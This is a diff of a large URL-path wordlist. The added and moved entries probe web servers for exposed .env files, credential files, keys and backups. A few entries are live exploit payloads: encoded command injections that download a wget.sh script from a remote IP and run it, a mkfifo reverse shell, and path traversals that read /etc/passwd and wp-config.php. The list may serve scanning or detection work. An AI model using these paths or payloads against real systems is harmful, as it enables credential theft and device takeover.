@@ -34,9 +34,9 @@ src/.env
 public/.env
 web/.env
 frontend/.env
-.env.backup
 _profiler/phpinfo
 server/.env
+.env.backup
 admin/.env
 config.js
 secrets.json
@@ -50,8 +50,8 @@ core/.env
 html/.env
 test.php
 .env.testing
-mcp
 database.sql
+mcp
 settings.py
 storage/.env
 backup.sql
@@ -71,10 +71,10 @@ db.sql
 .env.orig
 .svn/entries
 site.zip
-sitemap.xml
 .env.json
 dev/.env
 settings/.env
+sitemap.xml
 terraform.tfstate
 crm/.env
 package.json
@@ -92,14 +92,14 @@ error.log
 secrets.yml
 application/.env
 dashboard/.env
-sse
-login
-mcp/
 sendgrid.env
 staging/.env
 .env.local.php
 config.env
 shop/.env
+sse
+login
+mcp/
 info
 laravel.log
 settings.json
@@ -114,10 +114,8 @@ google-services.json
 local/.env
 media/.env
 new/.env
-*
 ../.env
 apps/.env
-developmentserver/metadatauploader
 main/.env
 mysql.sql
 server.js
@@ -125,9 +123,11 @@ debug/default/view?panel=config
 project/.env
 secrets.env
 test
+*
 app_dev.php/_profiler/open?file=app/config/parameters.yml
 base/.env
 demo/.env
+developmentserver/metadatauploader
 env-config.js
 env.json
 home/.env
@@ -157,7 +157,6 @@ sendgrid/.env.php
 test/.env.php
 twilio/.env.php
 var/.env.local.php
-api/mcp
 auth/.env
 configuration.json
 store/.env
@@ -168,8 +167,8 @@ aws.env
 bot/.env
 data/.env
 docs/.env
-geoserver/web/
 server.key
+api/mcp
 aws.yml
 back/.env
 bak/.env
@@ -177,6 +176,7 @@ credentials.xml
 services/.env
 beta/.env
 download/.env
+geoserver/web/
 requirements.txt
 saas/.env
 static/.env
@@ -1552,6 +1552,7 @@ old/aws_config
 one.one.one.one:443
 openai.json
 opt/.env
+order/.env
 packages/api/.env
 pandora_console/
 partymgr/control/main
@@ -1703,6 +1704,7 @@ $(pwd)/.env.production
 .dockerignore
 .eNv
 .env.
+.env.admin
 .env.azure
 .env.brevo
 .env.cache
@@ -1716,6 +1718,7 @@ $(pwd)/.env.production
 .env.mail
 .env.mailgun
 .env.mailjet
+.env.mysql
 .env.postgres
 .env.postmark
 .env.previous
@@ -1852,6 +1855,7 @@ assets/app.js
 assets/configs.json
 assets/index.min.js
 assets/other/service-account-credentials.json
+astro/.env
 aws-codecommit
 azure-pipelines.yml
 azure.yaml
@@ -1920,6 +1924,7 @@ controllers/.env
 core/persistence/.env
 counterwallet/.env
 cpanel/.env
+craft/.env
 credentials
 cryo_project/.env
 css/eonweb.css
@@ -2268,6 +2273,7 @@ themes/.env
 tiedostot/.env
 typo3/.env
 urlmem-app/.env
+utils/.env
 v1/graphql
 var/task/.env
 vendor.js
@@ -2463,11 +2469,14 @@ $(pwd)/.env.staging
 .env-backup.sql
 .env-bottleneck
 .env-breach.log
+.env-cert
 .env-ci.json
+.env-clean
 .env-cloud.env
 .env-compose
 .env-config.env
 .env-config.yml
+.env-crack
 .env-csrf-token
 .env-cypress
 .env-dashboard
@@ -2493,8 +2502,10 @@ $(pwd)/.env.staging
 .env-file
 .env-firewall.env
 .env-firewall.log
+.env-flask
 .env-git.log
 .env-gitlab.log
+.env-guide
 .env-haproxy
 .env-hashed
 .env-header.env
@@ -2505,8 +2516,10 @@ $(pwd)/.env.staging
 .env-iplist.env
 .env-job.log
 .env-journal
+.env-junit
 .env-jwt-secret
 .env-k8s.log
+.env-karma
 .env-key.pem
 .env-latency
 .env-lfi.log
@@ -2518,6 +2531,7 @@ $(pwd)/.env.staging
 .env-logfile
 .env-login.log
 .env-migrations
+.env-mocha
 .env-nginx
 .env-old.bak
 .env-options
@@ -2535,6 +2549,7 @@ $(pwd)/.env.staging
 .env-prod-local
 .env-prod.bak
 .env-production.bak
+.env-proxy
 .env-proxy.log
 .env-public
 .env-queue
@@ -2551,6 +2566,7 @@ $(pwd)/.env.staging
 .env-service.env
 .env-session-store
 .env-settings
+.env-setup
 .env-smtp.env
 .env-smtp.log
 .env-sqli.log
@@ -2563,6 +2579,7 @@ $(pwd)/.env.staging
 .env-stage.env
 .env-stage.log
 .env-status
+.env-store
 .env-supabase
 .env-tasks.yml
 .env-template
@@ -2701,6 +2718,7 @@ $(pwd)/.env.staging
 .env.nicobar.dev
 .env.node
 .env.node.local
+.env.npmrc
 .env.old.1
 .env.old.bak
 .env.original
@@ -2779,6 +2797,7 @@ $(pwd)/.env.staging
 .env.testing.local
 .env.tgz
 .env.tmp.jpg
+.env.token
 .env.token.bak
 .env.txt.gz
 .env.txt/html/.env
@@ -2805,9 +2824,13 @@ $(pwd)/.env.staging
 .envDev
 .env_
 .env_2
+.env_admin
 .env_archive
 .env_aws
+.env_build
+.env_cache
 .env_ci
+.env_cloud
 .env_config
 .env_config.json
 .env_copy.txt
@@ -2817,12 +2840,14 @@ $(pwd)/.env.staging
 .env_helpers
 .env_heroku
 .env_hidden
+.env_hooks
 .env_interfaces
 .env_local
 .env_mail_admin
 .env_mail_login
 .env_middleware
 .env_modules
+.env_oauth
 .env_orig
 .env_panel
 .env_private
@@ -2833,12 +2858,15 @@ $(pwd)/.env.staging
 .env_storage
 .env_tasks
 .env_themes
+.env_token
 .env_tokens
 .env_user
 .env_variables
+.env_vault
 .env_workers
 .envfile
 .environment.local
+.envs/.env
 .envs/.production/.django
 .envvars
 .envy
@@ -2905,6 +2933,7 @@ $(pwd)/.env.staging
 .msmtprc
 .mysql.env
 .netlify/functions/.env
+.nginx.env
 .node_repl_history
 .npm/anonymous-cli-metrics.json
 .npmignore
@@ -3194,6 +3223,7 @@ Stage/.env
 Staging/.env
 System/Ping
 Tests/Application/.env
+Theme/.env
 Trace.axd
 Travis/.env
 Upload/.env
@@ -3243,6 +3273,7 @@ aPp/.EnV
 aWs/.EnV
 about
 academy2019/.env
+access.env
 access_tokens.db
 accounting/api_keys.env
 accounts/.env
@@ -3326,6 +3357,7 @@ admincp/.env
 adminer/
 adminer/index.php
 administrateur/.env
+administrateur/.env.staging
 administration/.env
 administration/.env.bak
 administration/.env.dev
@@ -3345,10 +3377,12 @@ ads/.env
 ads_qu_merge/.env
 adv,/cgi-bin/weblogin.cgi?username=admin%27%3Bcd$%7BIFS%7D%2Ftmp%3Brm$%7BIFS%7D-rf$%7BIFS%7Dwget.sh%3Bwget$%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox$%7BIFS%7Dwget$%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh$%7BIFS%7Dwget.sh$%7BIFS%7Dzyxel.nas%3B&password=cling
 adv/.env
+adv/advDesenvolvimento-1003/.env
 adv2/.env
 adv3/.env
 advDesenvolvimento-1003/.env
 advanced/.env
+afasio/afasio/backend_Julia/.env
 afasio/backend_Julia/.env
 afterpay/settings.env
 agc/vicidial.php
@@ -3388,6 +3422,7 @@ api/.env,
 api/.env-example
 api/.env-sample
 api/.env.1
+api/.env.2
 api/.env.back
 api/.env.bk
 api/.env.ci
@@ -3406,6 +3441,7 @@ api/.env.stage
 api/.env.test.ci
 api/.env.test.local
 api/.env.travis
+api/.env.~
 api/.env/.env
 api/.env/.env.dev
 api/.env/.env.production
@@ -3810,6 +3846,8 @@ app.config.js
 app.db
 app.sqlite
 app.sqlite3
+app/.env.1
+app/.env.2
 app/.env.admin
 app/.env.back
 app/.env.db
@@ -3839,6 +3877,7 @@ app/config/parameters.php
 app/config/pimcore/google-api-private-key.json
 app/config/security.yml
 app/configura/.env
+app/configurationtion/.env
 app/configurationtionura/.env
 app/data/app_db.sqlite
 app/database.db
@@ -3862,6 +3901,7 @@ app/sqlite.db
 app/sqlite3.db
 app/webroot/database.sqlite
 app_dir/.env
+appli/.env
 application-dev.properties
 application.ini
 application.json
@@ -3922,9 +3962,11 @@ assets/js/config.js
 assets/kcfinder/browse.php
 assets/npm-debug.log
 assets/pubspec.yaml
+atoms/.env
 atoms/raphaelfonseca/.env
 auth/.env.1
 auth/.env.2
+auth/.env~
 auth/admin/main/console/config
 auth/admin/master/console/config
 auth/auth.json
@@ -3997,6 +4039,7 @@ backend/.env.config
 backend/.env.dev
 backend/.env.dev.local
 backend/.env.development.local
+backend/.env.development.sample
 backend/.env.dist
 backend/.env.docker
 backend/.env.docker.dev
@@ -4122,6 +4165,7 @@ blog.env
 blog/wp-content/themes/.env
 blog/wp/readme.html
 blog/www/.env
+blog1/.env
 bmwstory/.env
 boardDataWW.php
 bookchain-client/.env
@@ -4172,6 +4216,7 @@ card_scan.php?No=30&ReaderNo=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}ht
 casadosvidros/.env
 cassandra/.env.cql
 ceo/.env
+certs/.env
 cfcache.map
 cfg/.env
 cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh
@@ -4233,6 +4278,7 @@ client/.env.production
 client/.env.staging
 client/config.env
 client/mutual-fund-app/.env
+client_billing/authorizenet/.env
 clientes/.env
 clientes/laravel/.env
 clientes/laravel_inbox/.env
@@ -4399,6 +4445,7 @@ configuration/auth.json
 configurations/.env
 configurations/env/mailer.env
 configurationtion/.env
+configurationtionura/.env
 connector/.env
 console/login/getpwd?p=../.env
 console/phpinfo.php
@@ -4465,6 +4512,7 @@ cron/config.env
 cron/php/.env
 cryptomus.env
 css../.git/config
+ctevt/.env
 current/.env.bak
 current/.env.dev
 current/.env.dist
@@ -4827,6 +4875,7 @@ feature/.env.dev
 feature/.env.dist
 feature/.env.local
 feature/config.env
+ferramentas/redemaisbrasil/.env
 fetch
 files/.env.jpg
 files/FileZilla.xml
@@ -4893,6 +4942,7 @@ gdpr/.env
 gemini.yml
 gena.cgi?service=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}dlink;`
 geoserver/wfs?service=WFS&request=GetCapabilities
+geral/.env
 gerenciador_dev/.env
 getsamplebacklog?arg1=2d0ows2x9anpzaorxi9h4csmai08jjor&arg2=%7B%22type%22%3A%22client%22%2C%22earliest%22%3A%221676976316.328%7C%7Ccd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown3%7C%7Cx%22%2C%22latest%22%3A1676976916.328%2C%22origins%22%3A%5B%7B%22ip%22%3A%22172.233.165.139%3A80%22%2C%22source%22%3A0%7D%5D%2C%22seriesID%22%3A3%7D&arg3=undefined&arg4=undefined&arg5=undefined&arg6=undefined&arg7=undefined
 gists/cache/.env
@@ -4946,6 +4996,7 @@ helper/.env.local
 helper/config.env
 hf_token.env
 hgs-static/.env
+hidden.env
 hidden/.backup.env
 hidden/.env
 home
@@ -4983,6 +5034,7 @@ home/ec2-user/.miniconda/envs/aws/.env
 home/ec2-user/.ssh/.env
 home/ec2-user/.ssh/aws/.env
 home/ec2-user/.ssh/bin/.env
+home/ec2-user/.ssh/bin/aws/.env
 home/ec2-user/aws/.env
 home/ec2-user/aws/bin/.env
 home/ec2-user/aws/config/.env
@@ -5001,6 +5053,7 @@ home/ec2-user/bin/aws/.env
 home/ec2-user/bin/aws/bin/.env
 home/ec2-user/bin/aws/lib/.env
 home/ec2-user/bin/aws/src/.env
+home/ec2-user/bin/aws/tools/.env
 home/ec2-user/env/.env
 home/ec2-user/env/aws/.env
 home/ec2-user/env/bin/.env
@@ -5037,6 +5090,7 @@ httpboot/.env
 httpd.conf
 httpd/.env
 httpdocs/.env
+ibfv1/.env
 ibmq/creds.env
 icecast.xml
 id/.env
@@ -5046,6 +5100,7 @@ igtny.com/igt/app/.env
 ih2/.env
 ikiwiki/.env
 imadguennouni/.env
+imadguennouni/all/spotbills/.env
 images/..%2f..%2f..%2f..%2f.env
 img../.git/config
 imuva/.env
@@ -5103,6 +5158,7 @@ ios/.env
 ip-api.com:80
 iptv/.env
 issues.json
+james/.env
 japanese_school_website/.env
 java/.env
 javascript/.env
@@ -5137,6 +5193,7 @@ karma.conf.js
 kb/.env
 kcfinder/browse.php
 kemenhub/app/.env
+kevin/.env
 keycloak-client-secret.json
 keys/auth.json
 khabir/app/.env
@@ -5197,6 +5254,7 @@ laravel/.env.config
 laravel/.env.dev
 laravel/.env.dev.local
 laravel/.env.development.local
+laravel/.env.development.sample
 laravel/.env.dist
 laravel/.env.docker
 laravel/.env.docker.dev
@@ -5259,10 +5317,12 @@ lib/.env.save
 lib/auth.json
 lib/kcfinder/browse.php
 lib/python/.env
+lib64/.env
 library/auth.json
 libs.versions.toml
 libs/auth.json
 lighttpd.conf
+link/.env
 linusadmin-phpinfo.php
 litellm-config.yaml
 live.env
@@ -5279,6 +5339,7 @@ lms/.env.dist
 lms/.env.local
 lms/config.env
 loader-wizard.php
+lobby/.env
 local.env
 local/.env.example
 local/.env.prod
@@ -5335,6 +5396,7 @@ lordhand.ru/www/.env
 lrp-backend/.env
 lrvl/.env
 lte/.env
+lunar/.env
 m/.env
 mEdIa/.EnV
 magento/.env.composer
@@ -5383,6 +5445,7 @@ market/.env.dev
 market/.env.dist
 market/config.env
 market_place/.env
+market_place/mpbackoffice/.env
 marketing/.env
 marketing/.env.bak
 marketing/.env.dev
@@ -5506,12 +5569,14 @@ npm-shrinkwrap.json
 nucleus/.env
 nuget.config
 numwattana.com/.env
+nvagencies/gst/gst_system/.env
 oauth-credentials.json
 oauth/auth.json
 oauth/v2/api-docs
 objectif-750/.env
 objects/getImageMP4.php?base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw&format=jpg
 objects/getSpiritsFromVideo.php?base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw&format=jpg
+odata/.env
 office/.env
 officelara/.env
 old.env
@@ -5534,7 +5599,6 @@ ops/vagrant/.env
 option/.env
 orchestra/.env
 order/%252eenv
-order/.env
 out/.env
 out/.env.production
 outputs/.env
@@ -5588,6 +5652,7 @@ personal/sendgrid.env
 pesquisa/api/.env
 pgd/.env
 pgd/pgnim/.env
+pgnim/.env
 phinx.yaml
 phinx.yml
 php-fpm.conf
@@ -5630,6 +5695,7 @@ plataformaead-dev/.env
 platform/.env/conf/.env
 platformio.ini
 playground/.env
+plesk/.env
 plugin_static/.env
 plugins/*/.env
 plugins/.env.bak
@@ -5648,6 +5714,7 @@ portal2/.env
 portalmejora/.env
 portalmejora/backend/.env
 portfolio/.env
+portfolio/karyabersama_old/.env
 post-deployment/.vscode/.env
 postfixadmin/.env
 postgres/config.json
@@ -5725,6 +5792,7 @@ production/api/.env
 production/auth.json
 production/config.env
 products/.env
+professionaltuning/laravel/.env
 proftpd.conf
 project/.env.bak
 project/.env.dev
@@ -5748,6 +5816,7 @@ protected/data/sqlite3.db
 protected/sendgrid.env
 protokolle/.env
 protractor.conf.js
+proxy/.env
 proyecto_alerta/.env
 psalm.xml
 pt2/countries/src/.env
@@ -5761,6 +5830,7 @@ public/.env-sample
 public/.env.config
 public/.env.dev.local
 public/.env.development.local
+public/.env.development.sample
 public/.env.docker
 public/.env.docker.dev
 public/.env.jpg
@@ -5800,6 +5870,7 @@ qiwi/api.env
 qsr_server/device/getThumbnail?sourceUri=\'+-%3Brm%2B%2Ftmp%2Ff%3Bmkfifo%2B%2Ftmp%2Ff%3Bcat%2B%2Ftmp%2Ff%2B%7C%2B%2Fbin%2Fsh%2B-i%2B2%3E%261%2B%7C%2B%3Bcd+%2Ftmp%3Brm+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3B+curl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+lg.super%3B&targetUri=%2Ftmp%2Fthumb%2Ftest.jpg&mediaType=image&targetWidth=400&targetHeight=400&scaleType=crop&_=1537275717150
 query
 question2/.env
+queue/.env
 qv-frontend/.env
 rEaCt/.EnV
 rEgIsTeR/.eNv
@@ -5888,9 +5959,11 @@ sTaGiNg/.EnV
 sTrIpE/.eNv
 sa.bak
 sacv/.env
+safmanagement.it/publichtml/.env
 sai/.env
 sales/.env
 salesforce.js
+saml/extlib/simplesamlphp/.env
 samples/.env
 samples/chatroom/chatroom-spa/.env
 sandbox/stripe.env
@@ -5986,6 +6059,7 @@ sendinblue.env
 server-info.php
 server-info.php?v=HaLmL
 server-status?auto
+server.env
 server.ini
 server/.env.bak
 server/.env.dev
@@ -6063,6 +6137,7 @@ sicherung/.env
 signifyd/api_keys.env
 simpeg-code-dinkes/.env
 simplesamlphp/.env
+sirim/.env
 sistema/.env
 sistema/dompdf-master/.env
 site-library/.env
@@ -6080,9 +6155,11 @@ sitemanager.xml
 sites/auth.json
 sites/default/.env
 sitestatic/.env
+sitio/.env
 skck_sidoarjo_code/.env
 skin/.env
 skinning-api/.env
+skins/.env
 slr/application/configs/application.ini
 slr/routes/configs/routes.ini
 smb.conf
@@ -6095,6 +6172,7 @@ smtp/.cache/.env
 smtp/.internal-keys.env
 smtp/private-config.env
 snippets/html2pdf-master/.env
+solid/.env
 sonvuhong/.env
 soporte_18/api/.env
 source/.env
@@ -6103,6 +6181,7 @@ sources/.env.prod
 sources/.env.production
 sources/api/.env
 spa/.env
+spark/.env
 spartacus/.env
 spd/.env
 spearmint/.env
@@ -6264,6 +6343,7 @@ subscribe/.env
 subscriber/.env
 subscribers/.env
 subscription/.env
+suite/.env
 summatest/.env
 supermind/.env
 support/.env
@@ -6275,6 +6355,7 @@ swagger-ui/index.html
 swagger/
 swagger/index.html
 swagger/ui/index
+swift/.env
 swiftchats/.env
 switchboard.env
 symfony.lock
@@ -6343,6 +6424,7 @@ test/phpinfo.php
 test1/project/.env
 test_laravel/.env
 testdir/testfiles/extra.env
+teste/.env
 testfiles/.env
 testing/.env.bak
 testing/.env.dev
@@ -6410,8 +6492,10 @@ token.json
 tool/view/phpinfo.view.php
 tools/phpinfo.php
 topbrand/.env
+topup/.env
 tox.ini
 tps/.env
+trace/.env
 tracking/.env
 trade/.env
 transejecutivos/.env
@@ -6427,8 +6511,10 @@ twilio/.cache/.env
 twilio/.cache/aws/.env
 twilio/.cache/bin/.env
 twilio/.cache/bin/aws/.env
+twilio/.cache/bin/aws/bin/.env
 twilio/.cache/bin/aws/lib/.env
 twilio/.cache/bin/aws/src/.env
+twilio/.cache/bin/aws/tools/.env
 twilio/.conda/.env
 twilio/.conda/aws/.env
 twilio/.conda/bin/.env
@@ -6436,10 +6522,14 @@ twilio/.conda/bin/aws/.env
 twilio/.conda/bin/aws/bin/.env
 twilio/.conda/bin/aws/lib/.env
 twilio/.conda/bin/aws/src/.env
+twilio/.conda/bin/aws/tools/.env
 twilio/.config/.env
 twilio/.config/aws/.env
 twilio/.config/bin/.env
 twilio/.config/bin/aws/.env
+twilio/.config/bin/aws/bin/.env
+twilio/.config/bin/aws/lib/.env
+twilio/.config/bin/aws/src/.env
 twilio/.env
 twilio/.env.dev
 twilio/.env.example
@@ -6453,12 +6543,15 @@ twilio/.local/bin/aws/.env
 twilio/.local/bin/aws/bin/.env
 twilio/.local/bin/aws/lib/.env
 twilio/.local/bin/aws/src/.env
+twilio/.local/bin/aws/tools/.env
 twilio/.ssh/.env
 twilio/.ssh/aws/.env
 twilio/.ssh/bin/.env
 twilio/.ssh/bin/aws/.env
 twilio/.ssh/bin/aws/bin/.env
+twilio/.ssh/bin/aws/config/.env
 twilio/.ssh/bin/aws/lib/.env
+twilio/.ssh/bin/aws/scripts/.env
 twilio/.ssh/bin/aws/src/.env
 twilio/.ssh/bin/aws/tools/.env
 twilio/__tests__/.env
@@ -6489,6 +6582,7 @@ twilio/env/bin/aws/.env
 twilio/env/bin/aws/bin/.env
 twilio/env/bin/aws/config/.env
 twilio/env/bin/aws/lib/.env
+twilio/env/bin/aws/scripts/.env
 twilio/env/bin/aws/src/.env
 twilio/env/bin/aws/tools/.env
 twilio/envs/.env
@@ -6511,6 +6605,7 @@ twilio/uploads/.env
 twilio/v1/.env
 twilio/v2/.env
 twilio/web/.env
+twill/.env
 twitter/.env
 u/gevorg.hakobyan/blog/.env
 uRTime-Support/.env
@@ -6524,6 +6619,7 @@ umotion/modules/reporting/track_import_export.php
 unail-server/.env
 uniteddatabasedevelopment/.env
 unitedisposal/.env
+unity/.env
 unixtime/.env
 unsplash-downloader/.env
 update.sh
@@ -6677,6 +6773,7 @@ webstats/awstats.pl
 webvarejo-api/.env
 wechatplat/.env
 well-known/.env
+whats/.env
 whatsapp/.env
 whatsmark/.env
 whturk/.env
@@ -6712,6 +6809,7 @@ wp-content/plugins/hellopress/wp_filemanager.php
 wp-content/plugins/jekyll-exporter/.env
 wp-content/plugins/mm-plugin/inc/vendors/.env
 wp-content/plugins/newsletter/classes/Newsletter/Logs.php
+wp-content/plugins/prh-api/.env
 wp-content/plugins/site-editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=/etc/passwd
 wp-content/plugins/wp-migration-duplicator/includes/download.php?file=../../../wp-config.php
 wp-content/uploads/EnableMediaReplace.log
@@ -6733,6 +6831,7 @@ writable/db.sqlite3
 ws-config.example.json
 ws-config.json
 ws/.env
+ws/ec/.env
 ws/geral/.env
 ws_ftp.ini
 ws_ftp.log
@@ -7032,7 +7131,6 @@ zmusic-frontend/.env
 .env.1.bak
 .env.2.bak
 .env.?v=18e62112069df05c
-.env.admin
 .env.ai?v=18e6211209f3cfd9
 .env.algolia
 .env.anthropic?v=18e6211215ed637a
@@ -7067,7 +7165,6 @@ zmusic-frontend/.env
 .env.mail?v=18e6211c2a660806
 .env.mailchimp
 .env.mongo
-.env.mysql
 .env.nexmo
 .env.oauth
 .env.old?v=18e62112f7fca607
@@ -7508,6 +7605,7 @@ adminer%252ephp
 adminer.php?v=18e6211cf416bb7b
 adminer/index.php?v=18e6211cfb0016ce
 adminer?v=18e6211cf6bca464
+afq9w1scduskql
 agc/admin.php
 agc/astguiclient.php
 agc/index.php
@@ -7720,7 +7818,6 @@ assets/favicon.ico
 assets/js
 assets/js/
 astro.config.mjs?v=18e6211ff88b346e
-astro/.env
 attachments.zip
 auth/.env?v=Xq4xJ
 auth/signin
@@ -7824,6 +7921,7 @@ boaform/admin/formLogin?username=ec8&psd=ec8
 bootstrap.properties?v=18e6211cdd6f10be
 bootstrap.yml?v=18e6211cd7b9c98c
 bot/.env?v=18e6211f1ae24995
+bqwkuv06bo9sin
 build../.env
 build.tar.gz
 build.zip
@@ -8027,7 +8125,6 @@ core/info.php
 core/modules/system/
 core/static/css/standard-ui.css
 cpresources/
-craft/.env
 credentials%252exml
 credentials.js
 credentials.json?v=18e6211053e845fb
@@ -9164,7 +9261,6 @@ users/signin
 util/%2eenv?v=1xzww
 util/.env?v=1xzww
 utils/%2eenv?v=8AHVo
-utils/.env
 utils/.env?v=Or0pV
 utils/openai.js?v=18e62111264863fc
 utils/s3-aws.js
